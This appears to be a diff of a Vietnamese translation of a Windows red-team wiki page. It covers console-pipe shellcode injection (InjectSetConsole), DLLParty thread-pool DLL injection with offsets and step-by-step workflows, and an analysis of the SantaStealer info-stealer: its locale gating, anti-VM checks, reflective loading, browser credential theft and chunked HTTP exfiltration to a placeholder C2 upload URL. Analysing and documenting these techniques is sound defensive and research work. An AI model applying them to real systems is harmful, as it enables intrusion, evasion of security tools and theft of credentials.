+Một tiến trình con console tương tác cũng có thể được dùng làm **cơ chế chuyển payload**. Công cụ tiêm chuyển hướng đầu vào chuẩn của tiến trình con sang một pipe rồi gửi một dấu đánh dấu theo sau là shellcode. Sau khi chương trình console đọc dữ liệu vào bộ nhớ riêng của chính nó, công cụ tiêm tìm bộ đệm đó, cấp quyền thực thi cho nó rồi chuyển hướng một luồng con đến đó. Cách này tránh dùng `VirtualAllocEx` và `WriteProcessMemory`, nhưng đây vẫn là tiêm tiến trình chứ không phải một phương thức né tránh EDR nói chung.<sup>[[41]](#references)</sup>
 
-Dù được mô tả là "named-pipe", implementation tham chiếu gọi `CreatePipe`, hàm này tạo một **anonymous pipe**. Windows triển khai anonymous pipe bằng các đối tượng pipe có tên duy nhất ở bên trong, nhưng PoC không chọn đường dẫn `\\.\pipe\<name>` và cũng không gọi `CreateNamedPipe`. Nó tạo các handle có thể kế thừa với security descriptor mặc định, đặt handle đọc vào `STARTUPINFO.hStdInput`, đặt `STARTF_USESTDHANDLES` rồi khởi chạy một tiến trình con mới với tính năng kế thừa handle được bật. Do đó, PoC khởi chạy tệp thực thi console được cung cấp; nó không gắn pipe vào một tiến trình đang tồn tại.<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
+Mặc dù được mô tả là “named pipe”, bản triển khai tham chiếu gọi `CreatePipe`, hàm này tạo ra một **pipe ẩn danh**. Windows triển khai pipe ẩn danh bằng các đối tượng pipe có tên duy nhất ở bên trong, nhưng PoC không chọn đường dẫn `\\.\pipe\<name>` cũng không gọi `CreateNamedPipe`. Nó tạo các handle có thể kế thừa bằng bộ mô tả bảo mật mặc định, đặt handle đọc vào `STARTUPINFO.hStdInput`, bật `STARTF_USESTDHANDLES` và khởi chạy một tiến trình con mới với tính năng kế thừa handle được bật. Do đó, PoC này khởi chạy tệp thực thi console được cung cấp; nó không gắn pipe vào một tiến trình hiện có.<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
 
-### Quy trình tham chiếu
+### <span class="translation-source-anchor" id="reference-workflow"></span>Quy trình tham khảo
 
-Implementation sử dụng chuỗi bước sau:<sup>[[41]](#references)</sup>
+Phần triển khai sử dụng chuỗi bước sau:<sup>[[41]](#references)</sup>
 
-1. Tạo các cặp anonymous pipe cho `STDIN` và `STDOUT` của tiến trình con. Tắt tính năng kế thừa trên hai handle phía tiến trình cha và đóng các bản sao phía tiến trình con trong tiến trình cha sau khi tạo tiến trình.
+1. Tạo các cặp pipe ẩn danh cho `STDIN` và `STDOUT` của tiến trình con. Tắt tính kế thừa trên hai handle phía tiến trình cha và đóng các bản sao phía tiến trình con trong tiến trình cha sau khi tạo tiến trình.
 2. Khởi chạy một tệp thực thi tương tác như `netsh.exe` hoặc `nslookup.exe` với `CREATE_NEW_CONSOLE`. Tiến trình con kế thừa các handle chuẩn đã được chuyển hướng.
-3. Gửi toàn bộ mảng nhị phân `rawData` bằng `WriteFile` qua handle `STDIN` phía tiến trình cha. Chương trình console đọc các byte này và để lại một bản sao trong một trong các vùng đã commit riêng của nó.
-4. Duyệt không gian địa chỉ của tiến trình con bằng `VirtualQueryEx`, đọc các vùng `MEM_PRIVATE` ứng viên bằng `ReadProcessMemory` và tìm marker ở đầu `rawData`.
-5. Đổi quyền của buffer được tìm thấy thành `PAGE_EXECUTE_READWRITE` bằng `VirtualProtectEx`.
-6. Xác định luồng chính, tạm ngưng luồng đó, đặt `RIP` thành `found_address + 0x19` bằng `NtSetContextThread`, rồi tiếp tục luồng.
+3. Gửi toàn bộ mảng nhị phân `rawData` bằng `WriteFile` qua handle `STDIN` phía tiến trình cha. Chương trình console tiếp nhận các byte và lưu một bản sao trong một vùng đã cấp phát riêng tư của nó.
+4. Duyệt không gian địa chỉ của tiến trình con bằng `VirtualQueryEx`, đọc các vùng `MEM_PRIVATE` khả nghi bằng `ReadProcessMemory`, rồi tìm dấu đánh dấu ở đầu `rawData`.
+5. Đổi quyền của bộ đệm được tìm thấy thành `PAGE_EXECUTE_READWRITE` bằng `VirtualProtectEx`.
+6. Xác định luồng chính, tạm dừng luồng đó, đặt `RIP` thành `found_address + 0x19` bằng `NtSetContextThread`, rồi tiếp tục luồng.
 
 ```powershell
 InjectSetConsole.exe C:\Windows\System32\netsh.exe
 ```
 
-Triển khai được cung cấp chỉ dành cho x64: nó sửa đổi `CONTEXT.Rip`, còn payload nhúng là shellcode x64. `rawData` bắt đầu bằng một marker dài 25 byte, nên các byte thực thi bắt đầu tại offset hexadecimal `0x19`. Khi thay payload, hãy giữ nguyên bố cục đó hoặc cập nhật đồng bộ marker, search vector, kích thước mảng và offset thực thi. Các chú thích trong mã nguồn cũng liệt kê `0x0A`, `0x0D` và `0x1A` là bad character. Workflow này không thay đổi token hoặc đặc quyền của tiến trình con.<sup>[[41]](#references)</sup>
+Phần triển khai được cung cấp chỉ dành cho x64: nó sửa đổi `CONTEXT.Rip` và payload nhúng là shellcode x64. `rawData` bắt đầu bằng dấu đánh dấu dài 25 byte, vì vậy các byte thực thi bắt đầu tại độ lệch thập lục phân `0x19`. Khi thay payload, hãy giữ nguyên bố cục đó hoặc cập nhật đồng bộ dấu đánh dấu, véc-tơ tìm kiếm, kích thước mảng và độ lệch thực thi. Các chú thích trong mã nguồn cũng liệt kê `0x0A`, `0x0D` và `0x1A` là các ký tự không hợp lệ. Quy trình này không thay đổi token hoặc đặc quyền của tiến trình con.<sup>[[41]](#references)</sup>
 
-Để xem các helper native nhỏ và mẫu biên dịch payload, hãy tham khảo [Windows C Payloads](windows-local-privilege-escalation/windows-c-payloads.md).
+Để xem các trình trợ giúp native nhỏ và mẫu biên dịch payload, hãy xem [Payload C trên Windows](windows-local-privilege-escalation/windows-c-payloads.md).
 
-## DLL injection qua thread-pool callback không cần shellcode (DLLParty)
+## <span class="translation-source-anchor" id="thread-pool-callback-dll-injection-without-shellcode-dllparty"></span>Tiêm DLL bằng callback thread-pool, không dùng shellcode (DLLParty)
 
-DLLParty điều chỉnh kỹ thuật thread-pool injection kiểu PoolParty để khiến một worker hiện có trong target gọi `LoadLibraryA`, thay vì thực thi một callback stub được inject. Primitive dispatch của nó là một completion `TP_DIRECT` được đưa vào I/O completion port của pool trong target. Cách này không vượt qua quyền truy cập tiến trình: PoC gọi `OpenProcess(PROCESS_ALL_ACCESS)` và cần quyền đọc/ghi bộ nhớ target cũng như các handle worker-factory và completion-port có thể duplicate.<sup>[[46]](#references)[[47]](#references)</sup>
+DLLParty điều chỉnh kiểu tiêm thread-pool của PoolParty để khiến một worker hiện có của tiến trình đích gọi `LoadLibraryA`, thay vì thực thi một stub callback được tiêm vào. Cơ chế điều phối của nó là một completion `TP_DIRECT` được đưa vào cổng hoàn tất I/O của pool đích. Cách này không vượt qua quyền của tiến trình: PoC gọi `OpenProcess(PROCESS_ALL_ACCESS)` và cần bộ nhớ đích có thể đọc/ghi cùng các handle worker-factory và cổng hoàn tất có thể sao chép.<sup>[[46]](#references)[[47]](#references)</sup>
 
-Trên Windows x64, worker truyền một con trỏ tới `TP_CALLBACK_INSTANCE` nằm trên stack vào `RCX`, tức tham số callback đầu tiên. `LoadLibraryA` diễn giải chính con trỏ đó như một `LPCSTR`. Trên đường thực thi đã thử nghiệm, `TppWorkerThread` tạo con trỏ tại `RSP+0x178`, trong khi thao tác ghi thông thường đầu tiên vào đối tượng này diễn ra tại `RSP+0x1d0`. Vì vậy, một DLL path kết thúc bằng null và vừa trong phần đầu dài 0x58 byte có thể nằm ở đầu instance mà không bị ghi đè trước khi dispatch. Đây là quan sát chỉ áp dụng cho một build cụ thể, không phải bảo đảm ABI Windows được tài liệu hóa.<sup>[[46]](#references)[[47]](#references)</sup>
+Trên Windows x64, worker truyền một con trỏ đến `TP_CALLBACK_INSTANCE` nằm trên ngăn xếp vào `RCX`, đối số callback đầu tiên. `LoadLibraryA` diễn giải cùng con trỏ đó dưới dạng `LPCSTR`. Trong đường thực thi đã thử nghiệm, `TppWorkerThread` tạo con trỏ tại `RSP+0x178`, trong khi lệnh ghi thông thường đầu tiên của nó vào đối tượng đó nằm tại `RSP+0x1d0`. Do đó, một đường dẫn DLL kết thúc bằng null và vừa trong tiền tố 0x58 byte này có thể nằm ở đầu instance mà không bị ghi đè trước khi điều phối. Đây là quan sát riêng cho một bản dựng cụ thể, không phải bảo đảm ABI được Windows tài liệu hóa.<sup>[[46]](#references)[[47]](#references)</sup>
 
-Workflow tham khảo như sau:<sup>[[46]](#references)[[47]](#references)</sup>
+Quy trình tham khảo như sau:<sup>[[46]](#references)[[47]](#references)</sup>
 
-1. Liệt kê các handle của target bằng `NtQuerySystemInformation(SystemHandleInformation)` và xác định `TpWorkerFactory` bằng cách truy vấn các loại đối tượng. Duplicate một handle worker-factory và truy vấn `WorkerFactoryBasicInformation`; `StartParameter` cung cấp `TP_POOL` ở xa. Bỏ qua các factory có `TotalWorkerCount == 0`.
-2. Đọc `TP_POOL.CompletionPort` và duyệt danh sách worker nội bộ của pool. Trên build Windows 10 19045 x64 đã thử nghiệm (`ntdll.dll 10.0.19041.4842`), head nằm tại `pool+0x60`; mỗi link nằm tại `worker+0x10`, nên slot callback-instance tại `worker+0x38` bằng `link+0x28`. PoC kiểm tra căn chỉnh con trỏ, tính đối ứng của các link, quyền sở hữu pool, thread ID khác 0, node lặp lại và head danh sách ổn định.
-3. Ghi DLL path vào **mọi** slot worker tìm được vì bất kỳ worker nào cũng có thể nhận completion đang chờ. Đặt một `TP_DIRECT` có `Callback = LoadLibraryA` trong vùng nhớ ghi được của target. PoC dùng `last_slot-0x500` trên stack của worker thay vì `VirtualAllocEx`; offset này mang tính thử nghiệm và không được đè lên dữ liệu stack đang hoạt động.
-4. Duplicate handle completion-port của target và gọi `ZwSetIoCompletion(port, remote_direct, 0, 0, 0)`. Địa chỉ `TP_DIRECT` ở xa là completion key. Một worker hiện có sau đó gọi `LoadLibraryA` với con trỏ callback-instance đã bị ghi đè, nạp một DLL mà target có thể truy cập.
+1. Liệt kê các handle của tiến trình đích bằng `NtQuerySystemInformation(SystemHandleInformation)` và xác định `TpWorkerFactory` bằng cách truy vấn loại đối tượng. Sao chép một handle worker-factory rồi truy vấn `WorkerFactoryBasicInformation`; `StartParameter` cung cấp `TP_POOL` từ xa. Bỏ qua các factory có `TotalWorkerCount == 0`.
+2. Đọc `TP_POOL.CompletionPort` và duyệt danh sách worker riêng của pool. Trên bản dựng Windows 10 19045 x64 đã kiểm thử (`ntdll.dll 10.0.19041.4842`), đầu danh sách nằm tại `pool+0x60`; mỗi liên kết nằm tại `worker+0x10`, do đó slot callback-instance tại `worker+0x38` bằng `link+0x28`. PoC kiểm tra căn chỉnh con trỏ, tính đối ứng của liên kết, quyền sở hữu pool, ID luồng khác 0, các nút lặp lại và đầu danh sách ổn định.
+3. Ghi đường dẫn DLL vào **mọi** slot worker tìm được vì bất kỳ worker nào cũng có thể nhận completion đã xếp hàng. Đặt một `TP_DIRECT` có `Callback = LoadLibraryA` trong bộ nhớ đích có thể ghi. PoC dùng `last_slot-0x500` trên stack của worker thay vì `VirtualAllocEx`; độ lệch này mang tính thử nghiệm và không được chồng lấn với dữ liệu stack đang hoạt động.
+4. Sao chép handle completion-port của tiến trình đích rồi gọi `ZwSetIoCompletion(port, remote_direct, 0, 0, 0)`. Địa chỉ `TP_DIRECT` ở tiến trình đích là khóa completion. Sau đó, một worker hiện có gọi `LoadLibraryA` bằng con trỏ callback-instance đã bị ghi đè, nạp một DLL mà tiến trình đích có thể truy cập.
 
-PoC nhận PID của target (`DLLParty.exe <target_pid>`) và dùng một DLL path hard-code trong `DLLParty.cpp`; hãy đặt đường dẫn mà target có thể truy cập trước khi build executable x64. PoC cũng dùng địa chỉ `LoadLibraryA` trong tiến trình của chính nó làm callback ở xa, nên giả định địa chỉ đó hợp lệ trong target. Mã không kiểm tra độ dài path có vượt quá phần đầu 0x58 byte hay không, cũng không kiểm tra việc duyệt worker có tìm được slot nào trước khi truy cập phần tử cuối cùng. Hãy xác minh lại các offset nội bộ, bố cục stack và vùng nhớ có thể ghi cho build target. Việc bỏ `CreateRemoteThreadEx`, shellcode và `VirtualAllocEx` không loại bỏ các thao tác ghi xuyên tiến trình hoặc telemetry nạp DLL.<sup>[[46]](#references)[[47]](#references)</sup>
+PoC nhận PID tiến trình đích (`DLLParty.exe <target_pid>`) và dùng đường dẫn DLL được mã hóa cứng trong `DLLParty.cpp`; hãy đặt đường dẫn mà tiến trình đích có thể truy cập trước khi biên dịch tệp thực thi x64. Nó cũng dùng địa chỉ `LoadLibraryA` trong tiến trình của chính nó làm callback từ xa, nên giả định địa chỉ đó hợp lệ trong tiến trình đích. Mã không kiểm tra độ dài đường dẫn so với tiền tố 0x58 byte, cũng không kiểm tra việc duyệt worker có tìm thấy slot nào trước khi truy cập phần tử cuối hay không. Xác minh lại các độ lệch riêng, bố cục stack và vùng nhớ có thể ghi phù hợp với bản dựng đích. Việc bỏ `CreateRemoteThreadEx`, shellcode và `VirtualAllocEx` không loại bỏ thao tác ghi xuyên tiến trình hay telemetry về việc nạp DLL.<sup>[[46]](#references)[[47]](#references)</sup>
 
-## Tradecraft của SantaStealer nhằm né tránh không dùng file và đánh cắp thông tin xác thực
+## <span class="translation-source-anchor" id="santastealer-tradecraft-for-fileless-evasion-and-credential-theft"></span>Kỹ thuật của SantaStealer nhằm né tránh không dùng tệp và đánh cắp thông tin xác thực
 
-SantaStealer (còn gọi là BluelineStealer) cho thấy các info-stealer hiện đại kết hợp AV bypass, anti-analysis và truy cập thông tin xác thực trong cùng một workflow.<sup>[[24]](#references)</sup>
+SantaStealer (còn gọi là BluelineStealer) cho thấy các trình đánh cắp thông tin hiện đại kết hợp né tránh phần mềm diệt virus, chống phân tích và truy cập thông tin xác thực trong cùng một quy trình.<sup>[[24]](#references)</sup>
 
-### Kiểm tra layout bàn phím và trì hoãn trong sandbox
+### <span class="translation-source-anchor" id="keyboard-layout-gating--sandbox-delay"></span>Lọc theo bố cục bàn phím và trì hoãn trong sandbox
 
-- Một cờ cấu hình (`anti_cis`) liệt kê các layout bàn phím đã cài đặt thông qua `GetKeyboardLayoutList`. Nếu phát hiện layout Cyrillic, mẫu tạo một marker `CIS` rỗng rồi kết thúc trước khi chạy các stealer, đảm bảo nó không bao giờ kích hoạt tại các locale bị loại trừ, đồng thời để lại một dấu vết phục vụ hunting.
+- Một cờ cấu hình (`anti_cis`) liệt kê các bố cục bàn phím đã cài đặt bằng `GetKeyboardLayoutList`. Nếu phát hiện bố cục chữ Kirin, mẫu mã độc tạo một dấu hiệu `CIS` rỗng rồi chấm dứt trước khi chạy các mô-đun đánh cắp, đảm bảo nó không bao giờ kích hoạt ở các khu vực bị loại trừ, đồng thời để lại dấu vết phục vụ săn tìm.
 
 ```c
 HKL layouts[64];
@@ -1546,80 +1546,81 @@ for (int i = 0; i < count; i++) {
 Sleep(exec_delay_seconds * 1000); // config-controlled delay to outlive sandboxes
 ```
 
-### Logic `check_antivm` nhiều lớp
+### <span class="translation-source-anchor" id="layered-check_antivm-logic"></span>Logic `check_antivm` nhiều lớp
 
-- Biến thể A duyệt danh sách tiến trình, băm từng tên bằng checksum cuộn tùy chỉnh, rồi so sánh với các danh sách chặn được nhúng sẵn dành cho debugger/sandbox; nó lặp lại checksum với tên máy tính và kiểm tra các thư mục làm việc như `C:\analysis`.
-- Biến thể B kiểm tra thuộc tính hệ thống (ngưỡng số lượng tiến trình tối thiểu, thời gian uptime gần đây), gọi `OpenServiceA("VBoxGuest")` để phát hiện VirtualBox additions, và thực hiện kiểm tra thời gian quanh các khoảng sleep để phát hiện single-stepping. Bất kỳ dấu hiệu nào cũng khiến tiến trình dừng trước khi các module khởi chạy.
+- Biến thể A duyệt danh sách tiến trình, băm tên từng tiến trình bằng checksum cuộn tùy chỉnh rồi so sánh với danh sách chặn nhúng sẵn dành cho trình gỡ lỗi/sandbox; nó cũng tính lại checksum trên tên máy tính và kiểm tra các thư mục làm việc như `C:\analysis`.
+- Biến thể B kiểm tra các thuộc tính hệ thống (ngưỡng tối thiểu số lượng tiến trình, thời gian hoạt động gần đây), gọi `OpenServiceA("VBoxGuest")` để phát hiện các tiện ích bổ sung của VirtualBox và kiểm tra thời gian quanh các lần ngủ để phát hiện thao tác chạy từng bước. Chỉ cần phát hiện bất kỳ dấu hiệu nào, nó sẽ hủy trước khi khởi chạy các mô-đun.
 
-### Helper không cần file + nạp phản chiếu ChaCha20 hai lần
+### <span class="translation-source-anchor" id="fileless-helper--double-chacha20-reflective-loading"></span>Trình trợ giúp không dùng tệp + nạp phản chiếu ChaCha20 hai lớp
 
-- DLL/EXE chính nhúng một helper lấy thông tin xác thực Chromium; helper này được ghi xuống đĩa hoặc ánh xạ thủ công vào bộ nhớ. Ở chế độ fileless, helper tự phân giải imports/relocations nên không ghi bất kỳ thành phần nào xuống đĩa.
-- Helper đó lưu trữ một DLL ở giai đoạn hai được mã hóa hai lần bằng ChaCha20 (hai khóa 32 byte + nonce 12 byte). Sau cả hai lượt giải mã, nó nạp blob bằng phương pháp reflective (không dùng `LoadLibrary`) và gọi các export `ChromeElevator_Initialize/ProcessAllBrowsers/Cleanup`, được lấy từ [ChromElevator](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption).<sup>[[25]](#references)</sup>
-- Các routine ChromElevator dùng direct-syscall reflective process hollowing để inject vào một trình duyệt Chromium đang hoạt động, kế thừa các khóa AppBound Encryption, rồi giải mã mật khẩu/cookie/thẻ tín dụng trực tiếp từ cơ sở dữ liệu SQLite bất chấp các biện pháp hardening của ABE.
+- DLL/EXE chính nhúng một trình trợ giúp thông tin xác thực Chromium, được ghi ra đĩa hoặc ánh xạ thủ công vào bộ nhớ; ở chế độ không dùng tệp, nó tự phân giải các import/relocation nên không ghi ra bất kỳ tệp trợ giúp nào.
+- Trình trợ giúp đó lưu một DLL giai đoạn hai được mã hóa hai lần bằng ChaCha20 (hai khóa 32 byte + hai nonce 12 byte). Sau cả hai lượt, nó nạp phản chiếu blob (không dùng `LoadLibrary`) và gọi các hàm export `ChromeElevator_Initialize/ProcessAllBrowsers/Cleanup` có nguồn gốc từ [ChromElevator](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption).<sup>[[25]](#references)</sup>
+- Các routine ChromElevator dùng kỹ thuật làm rỗng tiến trình phản chiếu bằng direct syscall để tiêm mã vào trình duyệt Chromium đang chạy, kế thừa khóa AppBound Encryption và giải mã mật khẩu/cookie/thẻ tín dụng trực tiếp từ cơ sở dữ liệu SQLite bất chấp các biện pháp tăng cường bảo vệ ABE.
 
-### Thu thập dữ liệu trong bộ nhớ theo module & exfil HTTP chia đoạn
 
-- `create_memory_based_log` duyệt bảng con trỏ hàm toàn cục `memory_generators` và tạo một thread cho mỗi module được bật (Telegram, Discord, Steam, ảnh chụp màn hình, tài liệu, tiện ích mở rộng trình duyệt, v.v.). Mỗi thread ghi kết quả vào các buffer dùng chung và báo số lượng file sau khoảng thời gian join ~45 giây.
-- Sau khi hoàn tất, mọi thứ được nén bằng thư viện `miniz` liên kết tĩnh thành `%TEMP%\\Log.zip`. Sau đó, `ThreadPayload1` sleep 15 giây rồi gửi archive theo từng đoạn 10 MB qua HTTP POST đến `http://<C2>:6767/upload`, giả mạo boundary `multipart/form-data` của trình duyệt (`----WebKitFormBoundary***`). Mỗi đoạn thêm `User-Agent: upload`, `auth: <build_id>`, `w: <campaign_tag>` nếu có, và đoạn cuối cùng thêm `complete: true` để C2 biết quá trình ghép lại đã hoàn tất.
+### <span class="translation-source-anchor" id="modular-in-memory-collection--chunked-http-exfil"></span>Thu thập dữ liệu trong bộ nhớ theo mô-đun và trích xuất qua HTTP theo từng khối
+
+- `create_memory_based_log` lặp qua bảng con trỏ hàm toàn cục `memory_generators` và tạo một luồng cho mỗi mô-đun được bật (Telegram, Discord, Steam, ảnh chụp màn hình, tài liệu, tiện ích mở rộng trình duyệt, v.v.). Mỗi luồng ghi kết quả vào các bộ đệm dùng chung và báo số lượng tệp sau khoảng 45 giây chờ các luồng kết thúc.
+- Sau khi hoàn tất, mọi thứ được nén bằng thư viện `miniz` liên kết tĩnh thành `%TEMP%\\Log.zip`. Sau đó, `ThreadPayload1` ngủ 15 giây và truyền kho lưu trữ theo các khối 10 MB qua HTTP POST đến `http://<C2>:6767/upload`, giả mạo ranh giới `multipart/form-data` của trình duyệt (`----WebKitFormBoundary***`). Mỗi khối bổ sung `User-Agent: upload`, `auth: <build_id>`, `w: <campaign_tag>` tùy chọn, và khối cuối cùng thêm `complete: true` để máy chủ C2 biết việc ghép lại đã hoàn tất.
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
-- [1] [Chiến thuật né tránh nâng cao: Precision Module Stomping](https://medium.com/@toneillcodes/advanced-evasion-tradecraft-precision-module-stomping-b51feb0978fe)
+- [1] [Chiến thuật né tránh nâng cao: chiếm dụng chính xác mô-đun](https://medium.com/@toneillcodes/advanced-evasion-tradecraft-precision-module-stomping-b51feb0978fe)
 - [2] [toneillcodes/windows-process-injection](https://github.com/toneillcodes/windows-process-injection)
-- [3] [Crystal Kit – blog](https://rastamouse.me/crystal-kit/)
-- [4] [Crystal-Kit – GitHub](https://github.com/rasta-mouse/Crystal-Kit)
-- [5] [Elastic – Call stack: không còn ưu ái malware](https://www.elastic.co/security-labs/call-stacks-no-more-free-passes-for-malware)
+- [3] [Crystal Kit – nhật ký](https://rastamouse.me/crystal-kit/)
+- [4] [Bộ công cụ Crystal – GitHub](https://github.com/rasta-mouse/Crystal-Kit)
+- [5] [Elastic – Ngăn xếp lời gọi: không còn đường miễn phí cho phần mềm độc hại](https://www.elastic.co/security-labs/call-stacks-no-more-free-passes-for-malware)
 - [6] [Crystal Palace – tài liệu](https://tradecraftgarden.org/docs.html)
-- [7] [simplehook – mẫu](https://tradecraftgarden.org/simplehook.html)
-- [8] [stackcutting – mẫu](https://tradecraftgarden.org/stackcutting.html)
-- [9] [Draugr – PIC giả mạo call stack](https://github.com/NtDallas/Draugr)
+- [7] [simplehook – ví dụ](https://tradecraftgarden.org/simplehook.html)
+- [8] [stackcutting – ví dụ](https://tradecraftgarden.org/stackcutting.html)
+- [9] [Draugr – giả mạo ngăn xếp lời gọi PIC](https://github.com/NtDallas/Draugr)
 - [10] [Unit42 – Chuỗi lây nhiễm mới và kỹ thuật làm rối dựa trên ConfuserEx của DarkCloud Stealer](https://unit42.paloaltonetworks.com/new-darkcloud-stealer-infection-chain/)
-- [11] [Synacktiv – Bạn có nên tin tưởng zero trust? Vượt qua kiểm tra tư thế bảo mật của Zscaler](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
-- [12] [Check Point Research – Trước ToolShell: Khám phá các hoạt động ransomware trước đây của Storm-2603](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
-- [13] [Hexacorn – DLL ForwardSideLoading: Lạm dụng forwarded exports](https://www.hexacorn.com/blog/2025/08/19/dll-forwardsideloading/)
-- [14] [Danh mục forwarded exports của Windows 11 (apis_fwd.txt)](https://hexacorn.com/d/apis_fwd.txt)
-- [15] [Microsoft Learn – Thứ tự tìm kiếm dynamic-link library](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
-- [16] [Microsoft Learn – Bảo mật tiến trình và quyền truy cập](https://learn.microsoft.com/en-us/windows/win32/procthread/process-security-and-access-rights)
+- [11] [Synacktiv – Có nên tin vào zero trust? Vượt qua kiểm tra trạng thái thiết bị của Zscaler](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
+- [12] [Check Point Research – Trước ToolShell: Khám phá các chiến dịch ransomware trước đây của Storm-2603](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
+- [13] [Hexacorn – DLL ForwardSideLoading: Lạm dụng các export được chuyển tiếp](https://www.hexacorn.com/blog/2025/08/19/dll-forwardsideloading/)
+- [14] [Danh mục Forwarded Exports của Windows 11 (apis_fwd.txt)](https://hexacorn.com/d/apis_fwd.txt)
+- [15] [Microsoft Learn – Thứ tự tìm kiếm thư viện liên kết động](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
+- [16] [Microsoft Learn – Bảo mật quy trình và quyền truy cập](https://learn.microsoft.com/en-us/windows/win32/procthread/process-security-and-access-rights)
 - [17] [Microsoft – Tài liệu tham khảo EKU (MS-PPSEC)](https://learn.microsoft.com/openspecs/windows_protocols/ms-ppsec/651a90f3-e1f5-4087-8503-40d804429a88)
-- [18] [Sysinternals – Process Monitor](https://learn.microsoft.com/sysinternals/downloads/procmon)
+- [18] [Sysinternals – Trình giám sát tiến trình](https://learn.microsoft.com/sysinternals/downloads/procmon)
 - [19] [Trình khởi chạy CreateProcessAsPPL](https://github.com/2x7EQ13/CreateProcessAsPPL)
 - [20] [Zero Salarium – Đối phó với EDR nhờ sự bảo vệ của Protected Process Light (PPL)](https://www.zerosalarium.com/2025/08/countering-edrs-with-backing-of-ppl-protection.html)
 - [21] [Zero Salarium – Phá vỡ lớp bảo vệ của Windows Defender bằng kỹ thuật chuyển hướng thư mục](https://www.zerosalarium.com/2025/09/Break-Protective-Shell-Windows-Defender-Folder-Redirect-Technique-Symlink.html)
-- [22] [Microsoft – Tài liệu tham khảo lệnh mklink](https://learn.microsoft.com/windows-server/administration/windows-commands/mklink)
-- [23] [Check Point Research – Sau bức màn Pure: Từ RAT đến builder rồi coder](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [24] [Rapid7 – SantaStealer sắp đến: Một infostealer mới đầy tham vọng](https://www.rapid7.com/blog/post/tr-santastealer-is-coming-to-town-a-new-ambitious-infostealer-advertised-on-underground-forums)
-- [25] [ChromElevator – Giải mã Chrome App Bound Encryption](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)
-- [26] [Check Point Research – GachiLoader: Vô hiệu hóa malware Node.js bằng API tracing](https://research.checkpoint.com/2025/gachiloader-node-js-malware-with-api-tracing/)
+- [22] [Microsoft – tài liệu tham khảo lệnh mklink](https://learn.microsoft.com/windows-server/administration/windows-commands/mklink)
+- [23] [Check Point Research – Sau bức màn thuần khiết: Từ RAT đến trình dựng rồi đến lập trình viên](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [24] [Rapid7 – SantaStealer sắp đến thị trấn: Một mã đánh cắp thông tin mới đầy tham vọng](https://www.rapid7.com/blog/post/tr-santastealer-is-coming-to-town-a-new-ambitious-infostealer-advertised-on-underground-forums)
+- [25] [ChromElevator – Giải mã mã hóa App-Bound của Chrome](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)
+- [26] [Check Point Research – GachiLoader: Vô hiệu hóa phần mềm độc hại Node.js bằng cách truy vết API](https://research.checkpoint.com/2025/gachiloader-node-js-malware-with-api-tracing/)
 - [27] [Người đẹp ngủ trong rừng: Đưa Adaptix vào giấc ngủ bằng Crystal Palace](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty/)
 - [28] [SensePost – Đầu độc tham số tiến trình](https://sensepost.com/blog/2026/process-parameter-poisoning/)
-- [29] [Orange Cyberdefense – p3-loader](https://github.com/Orange-Cyberdefense/p3-loader)
-- [30] [Người đẹp ngủ trong rừng II: CFG, CET và giả mạo stack](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty-ii)
-- [31] [Che giấu sleep bằng Ekko](https://github.com/Cracked5pider/Ekko)
+- [29] [Orange Cyberdefense – bộ nạp p3](https://github.com/Orange-Cyberdefense/p3-loader)
+- [30] [Người đẹp ngủ trong rừng II: CFG, CET và giả mạo ngăn xếp](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty-ii)
+- [31] [Ngụy trang trạng thái ngủ của Ekko](https://github.com/Cracked5pider/Ekko)
 - [32] [SysWhispers4 – GitHub](https://github.com/JoasASantos/SysWhispers4)
-- [33] [blog.xpnsec.com - Ẩn Dotnet Etw](https://blog.xpnsec.com/hiding-your-dotnet-etw)
+- [33] [blog.xpnsec.com - Ẩn ETW của Dotnet](https://blog.xpnsec.com/hiding-your-dotnet-etw)
 - [34] [repnz/etw-providers-docs](https://github.com/repnz/etw-providers-docs)
 - [35] [trustedsec.com - Lạm dụng Chrome Remote Desktop trong hoạt động Red Team: Hướng dẫn thực tế](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide)
-- [36] [Check Point Research - BTR Reforged: Vũ khí hóa driver khắc phục của Defender thành một primitive thao tác kernel](https://research.checkpoint.com/2026/btr-reforged-weaponizing-defenders-remediation-driver-as-a-kernel-operation-primitive/)
-- [37] [Dump-GUY - BTR_CLI](https://github.com/Dump-GUY/BTR_CLI)
-- [38] [Mã đồng hành MDSec Function Peekaboo](https://github.com/mdsecactivebreach/functionpeekaboo)
-- [39] [MDSec - Function Peekaboo: Tạo hàm tự che giấu bằng LLVM](https://mdsec.co.uk/2025/10/function-peekaboo-crafting-self-masking-functions-using-llvm/)
-- [40] [Microsoft Learn - VirtualProtect](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-virtualprotect)
-- [41] [TwoSevenOneT - Mã nguồn InjectSetConsole](https://github.com/TwoSevenOneT/InjectSetConsole)
-- [42] [Microsoft Learn - Hàm CreatePipe](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-createpipe)
+- [36] [Check Point Research - BTR được cải tiến: Biến trình điều khiển khắc phục sự cố của Defender thành một nguyên thủy thao tác kernel](https://research.checkpoint.com/2026/btr-reforged-weaponizing-defenders-remediation-driver-as-a-kernel-operation-primitive/)
